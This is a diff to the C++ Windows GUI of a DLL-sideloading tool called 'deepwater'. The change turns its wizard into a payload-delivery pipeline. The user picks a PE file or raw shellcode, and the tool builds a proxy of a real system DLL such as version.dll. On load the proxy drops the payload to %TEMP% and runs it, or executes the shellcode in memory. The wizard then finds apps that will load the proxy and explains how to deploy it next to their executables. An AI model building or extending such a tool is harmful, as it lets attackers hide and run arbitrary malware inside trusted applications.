@@ -183,25 +183,26 @@ std::string guide_intro() {
     return
 "== deepwater guided sideload ==\n"
 "\n"
-"Follow the four steps in order. Each step's result appears here and the\n"
-"next button unlocks as soon as you can use it. Everything stays on this\n"
-"tab; the other tabs (Convert / Triage / Scan / Pair / Validate) are the\n"
-"advanced versions of the same steps.\n"
+"Four steps, in order. YOUR payload comes first; the next button\n"
+"unlocks as soon as you can use it. Everything stays on this tab - the\n"
+"other tabs are the advanced versions of the same steps.\n"
 "\n"
-"Step 1 - pick the DLL to sideload\n"
-"  Click Browse and choose the REAL DLL you want to mirror (for example\n"
-"  C:\\Windows\\System32\\version.dll), then click \"1. Analyze DLL\".\n"
-"  Expected: a score, its exports, and whether it is sideloadable at all.\n"
-"  Only have your own EXE? Convert it on the Convert tab first, then\n"
-"  come back and pick the converted DLL here.\n"
+"Step 1 - pick YOUR payload (the thing you want to run)\n"
+"  First flip the switch: \"PE file\" (your .exe or .dll) or \"Shellcode\"\n"
+"  (raw bytes, e.g. a .bin dump). Then click Browse, choose your file,\n"
+"  and click \"1. Analyze payload\". Expected: for a PE, its score and\n"
+"  exports; for shellcode, its byte size. If the shellcode file starts\n"
+"  with MZ it is really a PE - flip the switch and analyze again.\n"
 "\n"
-"Step 2 - craft & build the proxy\n"
-"  Click \"2. Craft & build proxy\". deepwater generates a proxy project\n"
-"  next to the DLL and compiles it automatically (no developer prompt\n"
-"  needed; the bundled MinGW in tools\\w64devkit is used when Visual\n"
-"  Studio is missing). The proxy is a byte-alike of the real DLL for the\n"
-"  loader, but shows a MessageBox payload so you SEE it fired.\n"
-"  Expected: \"build OK\" plus the proxy DLL path.\n"
+"Step 2 - pick the DLL to hide behind, then build\n"
+"  Click Browse next to the target box and choose the REAL DLL an app\n"
+"  would normally load (for example C:\\Windows\\System32\\version.dll),\n"
+"  then click \"2. Craft && build proxy\". deepwater builds a proxy of\n"
+"  that DLL with YOUR payload inside: on load it shows the deepwater\n"
+"  proof MessageBox first (so you SEE it fired), then runs your payload\n"
+"  (PE: dropped to %TEMP% and started; shellcode: executed in memory).\n"
+"  No compiler setup needed - the bundled MinGW is used without Visual\n"
+"  Studio. Expected: \"build OK\" plus the proxy DLL path.\n"
 "\n"
 "Step 3 - find apps that load it\n"
 "  Click \"3. Find apps that load it\". deepwater lists the applications\n"
@@ -218,7 +219,10 @@ std::string guide_intro() {
 "Done - real deployment: copy the proxy DLL (path from step 2) next to\n"
 "the app's EXE in a folder you can write, and start the app normally.\n"
 "Delete the proxy to restore stock behavior. Test only on systems you\n"
-"are authorized to test.\n";
+"are authorized to test.\n"
+"\n"
+"Note: want your EXE to BE the sideloaded module directly (no proxy)?\n"
+"Use the Convert tab: it turns an EXE into a loadable DLL.\n";
 }
 
 std::string guide_build_text(const GuideBuildResult& r) {
@@ -226,7 +230,7 @@ std::string guide_build_text(const GuideBuildResult& r) {
     if (!r.error.empty()) {
         o += "FAILED: " + r.error + "\n";
         if (!r.log.empty()) o += r.log;
-        o += "fix the reason above and click \"2. Craft & build proxy\" again.\n";
+        o += "fix the reason above and click \"2. Craft && build proxy\" again.\n";
         return o;
     }
     o += "project : " + r.project_dir + "\n";
@@ -257,9 +261,10 @@ enum : int {
     IDC_VAL_HOST = 140, IDC_VAL_HOSTB, IDC_VAL_DLL, IDC_VAL_DLLB,
     IDC_VAL_RUN, IDC_VAL_KEEP, IDC_VAL_OUT,
     IDC_CONVERT_PATH = 150, IDC_CONVERT_BROWSE, IDC_CONVERT_RUN, IDC_CONVERT_OUT,
-    IDC_GUIDE_PATH = 170, IDC_GUIDE_BROWSE, IDC_GUIDE_ANALYZE,
-    IDC_GUIDE_BUILD, IDC_GUIDE_FIND, IDC_GUIDE_TEST, IDC_GUIDE_HOST,
-    IDC_GUIDE_HOSTB, IDC_GUIDE_LIST, IDC_GUIDE_OUT,
+    IDC_GUIDE_PATH = 170, IDC_GUIDE_BROWSE, IDC_GUIDE_KIND_PE,
+    IDC_GUIDE_KIND_SC, IDC_GUIDE_ANALYZE, IDC_GUIDE_TGT, IDC_GUIDE_TGTB,
+    IDC_GUIDE_BUILD, IDC_GUIDE_HOST, IDC_GUIDE_HOSTB, IDC_GUIDE_FIND,
+    IDC_GUIDE_TEST, IDC_GUIDE_LIST, IDC_GUIDE_OUT,
     IDC_NOTE_TRI = 160, IDC_NOTE_SCAN, IDC_NOTE_PAIR, IDC_NOTE_VAL, IDC_NOTE_CONV,
     IDC_NOTE_GUIDE = 166,
     IDM_OPEN = 9001, IDM_EXIT, IDM_ABOUT,
@@ -304,16 +309,21 @@ struct AppState {
          conv_out = nullptr;
     HWND note_conv = nullptr;
 
-    // Guide wizard (tab 0): the whole pipeline behind four buttons.
-    HWND g_path = nullptr, g_browse = nullptr, g_analyze = nullptr,
-         g_build = nullptr, g_find = nullptr, g_test = nullptr,
-         g_host = nullptr, g_hostb = nullptr, g_list = nullptr,
-         g_out = nullptr;
+    // Guide wizard (tab 0): payload first, then the DLL to hide behind.
+    HWND g_path = nullptr, g_browse = nullptr, g_kind_pe = nullptr,
+         g_kind_sc = nullptr, g_analyze = nullptr, g_tgt = nullptr,
+         g_tgtb = nullptr, g_build = nullptr, g_host = nullptr,
+         g_hostb = nullptr, g_find = nullptr, g_test = nullptr,
+         g_list = nullptr, g_out = nullptr;
     HWND note_guide = nullptr;
-    std::string guide_target;        // analyzed target DLL path
-    bool guide_target_ok = false;    // step 1 succeeded
     std::string guide_proxy_dll;     // built proxy (step 2)
     std::vector<PairCandidate> guide_pairs;  // step 3 rows, for click-choose
+
+    // step-1 payload state (bytes live here, the build worker copies them)
+    bool guide_payload_ok = false;
+    bool guide_payload_is_sc = false;   // switch: shellcode vs PE file
+    bool guide_payload_is_dll = false;  // PE payload: DLL vs EXE
+    std::vector<uint8_t> guide_payload;
 
     int tab = 0;
     bool busy = false;
@@ -503,14 +513,15 @@ void set_busy(AppState* s, bool busy, const std::string& status) {
     if (!status.empty()) set_status(s, status);
     if (!busy) guide_refresh(s); // wizard buttons are progress-gated
 }
-
 // Enable the wizard's step buttons according to what has been achieved so
 // far: step 1 always available, later steps unlock as their inputs exist.
 void guide_refresh(AppState* s) {
     if (s->busy) return;
     EnableWindow(s->g_analyze, TRUE);
-    EnableWindow(s->g_build, s->guide_target_ok ? TRUE : FALSE);
-    EnableWindow(s->g_find, s->guide_target_ok ? TRUE : FALSE);
+    EnableWindow(s->g_build,
+                 (s->guide_payload_ok &&
+                  !get_text(s->g_tgt).empty()) ? TRUE : FALSE);
+    EnableWindow(s->g_find, !get_text(s->g_tgt).empty() ? TRUE : FALSE);
     EnableWindow(s->g_test,
                  (!s->guide_proxy_dll.empty() &&
                   !get_text(s->g_host).empty()) ? TRUE : FALSE);
@@ -645,29 +656,41 @@ void layout(AppState* s) {
     const int y2 = y1 + kRowH + kM;
     const int y3 = y2 + kRowH + kM;
 
-    // guide: [target][Browse][1. Analyze] / [2. Build][3. Find][4. Test] [host][Browse]
-    //        / candidate list / output
+    // guide: [payload][Browse][PE][SC][1. Analyze] / [target][Browse][2. Build]
+    //        / [host][Browse][3. Find][4. Test] / candidate list / output
     {
-        const int runx = R - kRw;
-        const int bx = runx - kM - kBw;
-        place(s->g_path, L, y1, bx - kM - L, kRowH);
-        place(s->g_browse, bx, y1, kBw, kRowH);
-        place(s->g_analyze, runx, y1, kRw + 30, kRowH);
+        const int rbw = 92, scw = 118, aw = 150;
+        const int ax = R - aw;
+        const int scx = ax - kM - scw;
+        const int rbx = scx - kM - rbw;
+        const int bx1 = rbx - kM - kBw;
+        place(s->g_path, L, y1, bx1 - kM - L, kRowH);
+        place(s->g_browse, bx1, y1, kBw, kRowH);
+        place(s->g_kind_pe, rbx, y1 + 3, rbw, 18);
+        place(s->g_kind_sc, scx, y1 + 3, scw, 18);
+        place(s->g_analyze, ax, y1, aw, kRowH);
 
-        const int b2w = 148, b3w = 168, b4w = 140;
-        place(s->g_build, L, y2, b2w, kRowH);
-        place(s->g_find, L + b2w + kM, y2, b3w, kRowH);
-        place(s->g_test, L + b2w + kM + b3w + kM, y2, b4w, kRowH);
-        const int hostx = L + b2w + kM + b3w + kM + b4w + kM;
-        const int hbx = R - kBw;
-        place(s->g_host, hostx, y2, hbx - kM - hostx > 60 ? hbx - kM - hostx : 60,
-              kRowH);
-        place(s->g_hostb, hbx, y2, kBw, kRowH);
+        const int bw2 = 170;
+        const int bx2 = R - bw2;
+        const int tbx = bx2 - kM - kBw;
+        place(s->g_tgt, L, y2, tbx - kM - L, kRowH);
+        place(s->g_tgtb, tbx, y2, kBw, kRowH);
+        place(s->g_build, bx2, y2, bw2, kRowH);
 
-        const int total = disp.bottom - kM - y3;
+        const int fw = 168, tw = 140;
+        const int tx = R - tw;
+        const int fx = tx - kM - fw;
+        const int hbx = fx - kM - kBw;
+        place(s->g_host, L, y3, hbx - kM - L, kRowH);
+        place(s->g_hostb, hbx, y3, kBw, kRowH);
+        place(s->g_find, fx, y3, fw, kRowH);
+        place(s->g_test, tx, y3, tw, kRowH);
+
+        const int y4 = y3 + kRowH + kM;
+        const int total = disp.bottom - kM - y4;
         const int listh = total * 35 / 100;
-        place(s->g_list, L, y3, W, listh);
-        place(s->g_out, L, y3 + listh + kM, W, total - listh - kM);
+        place(s->g_list, L, y4, W, listh);
+        place(s->g_out, L, y4 + listh + kM, W, total - listh - kM);
         reflow_last_col(s->g_list, 4, 240 + 70 + 180);
     }
     // convert: [exe][Browse][Convert] / output
@@ -737,8 +760,9 @@ void show_tab(AppState* s, int idx) {
     SendMessageW(s->tabs, TCM_SETCURSEL, static_cast<WPARAM>(idx), 0);
 
     // Tab order: 0 Guide, 1 Convert, 2 Triage, 3 Scan, 4 Pair, 5 Validate.
-    HWND gd[] = {s->g_path, s->g_browse, s->g_analyze, s->g_build, s->g_find,
-                 s->g_test, s->g_host, s->g_hostb, s->g_list, s->g_out};
+    HWND gd[] = {s->g_path, s->g_browse, s->g_kind_pe, s->g_kind_sc,
+                 s->g_analyze, s->g_tgt, s->g_tgtb, s->g_build, s->g_host,
+                 s->g_hostb, s->g_find, s->g_test, s->g_list, s->g_out};
     HWND cnv[] = {s->conv_path, s->conv_browse, s->conv_run, s->conv_out};
     HWND tri[] = {s->tri_path, s->tri_browse, s->tri_run, s->tri_out};
     HWND scn[] = {s->scan_dir, s->scan_browse, s->scan_run, s->scan_list};
@@ -749,7 +773,7 @@ void show_tab(AppState* s, int idx) {
         for (size_t i = 0; i < n; ++i)
             ShowWindow(arr[i], vis ? SW_SHOW : SW_HIDE);
     };
-    set_vis(gd, 10, idx == 0);
+    set_vis(gd, 14, idx == 0);
     set_vis(cnv, 4, idx == 1);
     set_vis(tri, 4, idx == 2);
     set_vis(scn, 4, idx == 3);
@@ -758,9 +782,10 @@ void show_tab(AppState* s, int idx) {
 
     // Set note text for the selected tab (index matches the tab order above)
     const wchar_t* note_texts[] = {
-        L"Guide: the four-step sideload wizard. Pick the DLL to mirror, craft "
-        "and build its proxy, find apps that load it, test end to end. Full "
-        "instructions are in the output pane on this tab.",
+        L"Guide: the four-step sideload wizard. Step 1 picks YOUR payload "
+        "(PE or shellcode switch), step 2 builds the proxy that hides it "
+        "behind a real DLL, step 3 finds apps that load it, step 4 tests "
+        "end to end. Full instructions are in the output pane on this tab.",
         L"Convert: Convert an EXE to a DLL for sideloading. The converter changes "
         "the PE from EXE to DLL subsystem, injects a stub, builds an export "
         "directory, and neutralizes CFG. Expected: converted DLL at the output "
@@ -977,30 +1002,88 @@ void start_convert(AppState* s) {
 
 // ---- guide wizard workers ----
 
+std::vector<uint8_t> read_bytes(const std::string& path, std::string& err) {
+    std::ifstream f(path, std::ios::binary);
+    if (!f) { err = "cannot open " + path; return {}; }
+    std::vector<uint8_t> data((std::istreambuf_iterator<char>(f)),
+                              std::istreambuf_iterator<char>());
+    return data;
+}
+
 void start_guide_analyze(AppState* s) {
     if (s->busy) return;
     const std::string path = get_text(s->g_path);
     if (path.empty()) {
         MessageBoxW(s->hwnd,
-                    L"Pick the DLL to sideload first (Browse), then click "
-                    L"1. Analyze DLL.",
+                    L"Pick your payload first (Browse), then click "
+                    L"1. Analyze payload.",
                     L"deepwater", MB_OK | MB_ICONINFORMATION);
         return;
     }
-    set_busy(s, true, "guide: analyzing " + path + " ...");
-    std::thread([sp = s->self, path]() {
-        auto* p = new Assessment(assess_file(path, sp->ds));
+    const bool is_sc =
+        SendMessageW(s->g_kind_sc, BM_GETCHECK, 0, 0) == BST_CHECKED;
+    set_busy(s, true, "guide: analyzing payload " + path + " ...");
+    std::thread([sp = s->self, path, is_sc]() {
+        auto* r = new GuideAnalyze();
+        r->path = path;
+        r->is_shellcode = is_sc;
+        std::string err;
+        r->bytes = read_bytes(path, err);
+        if (!err.empty()) {
+            r->error = err;
+        } else if (r->bytes.empty()) {
+            r->error = "payload file is empty";
+        } else if (is_sc) {
+            r->ok = true;
+            r->size = r->bytes.size();
+            char buf[192];
+            std::snprintf(buf, sizeof buf,
+                          "step 1 - analyze payload\n"
+                          "kind    : shellcode (raw bytes)\n"
+                          "file    : %s\n"
+                          "size    : %zu bytes\n",
+                          path.c_str(), r->bytes.size());
+            r->text = buf;
+            if (r->bytes.size() >= 2 && r->bytes[0] == 'M' && r->bytes[1] == 'Z')
+                r->text += "warning : file starts with MZ - this looks like a "
+                            "PE, not shellcode. Flip the switch to \"PE file\" "
+                            "and analyze again.\n";
+        } else {
+            PeImage pimg = parse_pe_file(path);
+            if (!pimg.valid) {
+                r->error = pimg.error;
+            } else {
+                r->ok = true;
+                r->is_dll = pimg.is_dll;
+                r->size = r->bytes.size();
+                const Assessment a = assess_file(path, sp->ds);
+                r->text = "step 1 - analyze payload\n" +
+                          (a.ok ? gui_fmt::triage_text(a)
+                                : "assessment: " + a.error + "\n") +
+                          (pimg.is_dll
+                               ? std::string("payload kind: PE (DLL) - the "
+                                              "proxy will drop it to %%TEMP%% "
+                                              "and LoadLibrary it\n")
+                               : std::string("payload kind: PE (EXE) - the "
+                                              "proxy will drop it to %%TEMP%% "
+                                              "and launch it detached\n"));
+            }
+        }
         if (!PostMessageW(sp->hwnd, WM_APP_GUIDE_ANALYZE, 0,
-                          reinterpret_cast<LPARAM>(p)))
-            delete p;
+                          reinterpret_cast<LPARAM>(r)))
+            delete r;
     }).detach();
 }
 
 void start_guide_build(AppState* s) {
-    if (s->busy || !s->guide_target_ok) return;
-    const std::string target = s->guide_target;
+    if (s->busy) return;
+    const std::string target = get_text(s->g_tgt);
+    if (!s->guide_payload_ok || target.empty()) return;
+    const bool is_sc = s->guide_payload_is_sc;
+    const bool pe_is_dll = s->guide_payload_is_dll;
+    const std::vector<uint8_t> payload = s->guide_payload; // copied for worker
     set_busy(s, true, "guide: generating + building the proxy ...");
-    std::thread([sp = s->self, target]() {
+    std::thread([sp = s->self, target, is_sc, pe_is_dll, payload]() {
         auto* r = new GuideBuildResult();
         r->target = target;
         do {
@@ -1011,6 +1094,15 @@ void start_guide_build(AppState* s) {
             po.out_dir = (t.parent_path() /
                           ("deepwater_proxy_" + t.stem().string())).string();
             po.out_name = t.filename().string();
+            po.proof_box = true; // validate's box check keys on this caption
+            if (is_sc) {
+                po.payload = PayloadKind::Shellcode;
+                po.shellcode = payload;
+            } else {
+                po.payload = PayloadKind::PeFile;
+                po.pe_payload = payload;
+                po.pe_is_dll = pe_is_dll;
+            }
             char self_exe[MAX_PATH] = {};
             if (GetModuleFileNameA(nullptr, self_exe, MAX_PATH) > 0)
                 po.deepwater_exe = self_exe;
@@ -1038,8 +1130,9 @@ void start_guide_build(AppState* s) {
 }
 
 void start_guide_find(AppState* s) {
-    if (s->busy || !s->guide_target_ok) return;
-    const std::string path = s->guide_target;
+    if (s->busy) return;
+    const std::string path = get_text(s->g_tgt);
+    if (path.empty()) return;
     set_busy(s, true, "guide: finding apps that load " + path + " ...");
     std::thread([sp = s->self, path]() {
         auto* p = new PairResult(pair_analyze(path, sp->ds));
@@ -1208,6 +1301,24 @@ LRESULT CALLBACK wnd_proc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
                 if (!p.empty()) SetWindowTextW(s->g_path, widen(p).c_str());
                 return 0;
             }
+            if (id == IDC_GUIDE_TGTB) {
+                const std::string p = browse_file(hwnd);
+                if (!p.empty()) {
+                    SetWindowTextW(s->g_tgt, widen(p).c_str());
+                    guide_refresh(s);
+                }
+                return 0;
+            }
+            if ((id == IDC_GUIDE_KIND_PE || id == IDC_GUIDE_KIND_SC) &&
+                HIWORD(wParam) == BN_CLICKED) {
+                guide_refresh(s);
+                return 0;
+            }
+            if ((id == IDC_GUIDE_TGT || id == IDC_GUIDE_HOST) &&
+                HIWORD(wParam) == EN_CHANGE) {
+                guide_refresh(s);
+                return 0;
+            }
             if (id == IDC_GUIDE_ANALYZE) { start_guide_analyze(s); return 0; }
             if (id == IDC_GUIDE_BUILD) { start_guide_build(s); return 0; }
             if (id == IDC_GUIDE_FIND) { start_guide_find(s); return 0; }
@@ -1351,32 +1462,29 @@ LRESULT CALLBACK wnd_proc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         }
 
         case WM_APP_GUIDE_ANALYZE: {
-            auto* p = reinterpret_cast<Assessment*>(lParam);
+            auto* p = reinterpret_cast<GuideAnalyze*>(lParam);
             std::string text;
             if (!p->ok) {
-                text = "step 1 - analyze the DLL\nFAILED: " + p->error +
-                       "\npick a real DLL and click \"1. Analyze DLL\" again.\n";
-                s->guide_target_ok = false;
-            } else if (!p->img.is_dll) {
-                text = "step 1 - analyze the DLL\n" + p->path +
-                       " is an EXE, not a DLL. If your payload is an EXE, "
-                       "convert it on the Convert tab first, then pick the "
-                       "converted DLL here.\n";
-                s->guide_target_ok = false;
+                text = "step 1 - analyze payload\nFAILED: " + p->error +
+                       "\ncheck the switch (PE file / shellcode) and the "
+                       "path, then click \"1. Analyze payload\" again.\n";
+                s->guide_payload_ok = false;
             } else {
-                s->guide_target = p->path;
-                s->guide_target_ok = true;
-                text = "step 1 - analyze the DLL\n" +
-                       gui_fmt::triage_text(*p) +
-                       "\nstep 1 done. Next: click \"2. Craft & build "
-                       "proxy\".\n";
+                s->guide_payload_ok = true;
+                s->guide_payload_is_sc = p->is_shellcode;
+                s->guide_payload_is_dll = p->is_dll;
+                s->guide_payload = std::move(p->bytes);
+                text = p->text +
+                       "\nstep 1 done - payload locked in (" +
+                       std::to_string(s->guide_payload.size()) +
+                       " bytes).\nNext: pick the DLL to hide behind in the "
+                       "target box and click \"2. Craft && build proxy\".\n";
             }
             set_multiline(s->g_out, text);
             set_busy(s, false,
-                     p->ok && p->img.is_dll
-                         ? "guide step 1 done: " + p->file_name +
-                               " - ready to craft the proxy"
-                         : "guide step 1 failed - see the output pane");
+                     p->ok ? "guide step 1 done: payload ready (" +
+                                 std::to_string(p->size) + " bytes)"
+                           : "guide step 1 failed - see the output pane");
             delete p;
             return 0;
         }
@@ -1604,23 +1712,35 @@ int run_gui(void* hinstance_void, const std::string& initial) {
     const DWORD list_s = WS_CHILD | WS_VISIBLE | WS_TABSTOP | WS_BORDER |
                          LVS_REPORT | LVS_SINGLESEL | LVS_SHOWSELALWAYS;
 
-    // guide (wizard, first tab)
+    // guide (wizard, first tab): payload row / target row / test row
     s->g_path = mk(s->hwnd, 0, L"EDIT", L"", edit_s, 0, 0, 100, kRowH,
                    IDC_GUIDE_PATH, inst, ui_font);
     s->g_browse = mk(s->hwnd, 0, L"BUTTON", L"Browse...", btn_s, 0, 0, kBw,
                      kRowH, IDC_GUIDE_BROWSE, inst, ui_font);
-    s->g_analyze = mk(s->hwnd, 0, L"BUTTON", L"1. Analyze DLL", btn_s, 0, 0,
-                      kRw + 30, kRowH, IDC_GUIDE_ANALYZE, inst, ui_font);
+    s->g_kind_pe = mk(s->hwnd, 0, L"BUTTON", L"PE file",
+                      WS_CHILD | WS_VISIBLE | WS_TABSTOP | BS_AUTORADIOBUTTON |
+                          WS_GROUP,
+                      0, 0, 92, 18, IDC_GUIDE_KIND_PE, inst, ui_font);
+    s->g_kind_sc = mk(s->hwnd, 0, L"BUTTON", L"Shellcode",
+                      WS_CHILD | WS_VISIBLE | WS_TABSTOP | BS_AUTORADIOBUTTON,
+                      0, 0, 118, 18, IDC_GUIDE_KIND_SC, inst, ui_font);
+    SendMessageW(s->g_kind_pe, BM_SETCHECK, BST_CHECKED, 0);
+    s->g_analyze = mk(s->hwnd, 0, L"BUTTON", L"1. Analyze payload", btn_s, 0,
+                      0, 150, kRowH, IDC_GUIDE_ANALYZE, inst, ui_font);
+    s->g_tgt = mk(s->hwnd, 0, L"EDIT", L"", edit_s, 0, 0, 100, kRowH,
+                  IDC_GUIDE_TGT, inst, ui_font);
+    s->g_tgtb = mk(s->hwnd, 0, L"BUTTON", L"Browse...", btn_s, 0, 0, kBw,
+                   kRowH, IDC_GUIDE_TGTB, inst, ui_font);
     s->g_build = mk(s->hwnd, 0, L"BUTTON", L"2. Craft && build proxy", btn_s,
-                    0, 0, 148, kRowH, IDC_GUIDE_BUILD, inst, ui_font);
-    s->g_find = mk(s->hwnd, 0, L"BUTTON", L"3. Find apps that load it", btn_s,
-                   0, 0, 168, kRowH, IDC_GUIDE_FIND, inst, ui_font);
-    s->g_test = mk(s->hwnd, 0, L"BUTTON", L"4. Test end to end", btn_s, 0, 0,
-                   140, kRowH, IDC_GUIDE_TEST, inst, ui_font);
+                    0, 0, 170, kRowH, IDC_GUIDE_BUILD, inst, ui_font);
     s->g_host = mk(s->hwnd, 0, L"EDIT", L"", edit_s, 0, 0, 100, kRowH,
                    IDC_GUIDE_HOST, inst, ui_font);
     s->g_hostb = mk(s->hwnd, 0, L"BUTTON", L"Browse...", btn_s, 0, 0, kBw,
                     kRowH, IDC_GUIDE_HOSTB, inst, ui_font);
+    s->g_find = mk(s->hwnd, 0, L"BUTTON", L"3. Find apps that load it", btn_s,
+                   0, 0, 168, kRowH, IDC_GUIDE_FIND, inst, ui_font);
+    s->g_test = mk(s->hwnd, 0, L"BUTTON", L"4. Test end to end", btn_s, 0, 0,
+                   140, kRowH, IDC_GUIDE_TEST, inst, ui_font);
     s->g_list = mk(s->hwnd, 0, WC_LISTVIEWW, L"", list_s, 0, 0, 100, 100,
                    IDC_GUIDE_LIST, inst, ui_font);
     SendMessageW(s->g_list, LVM_SETEXTENDEDLISTVIEWSTYLE, 0,
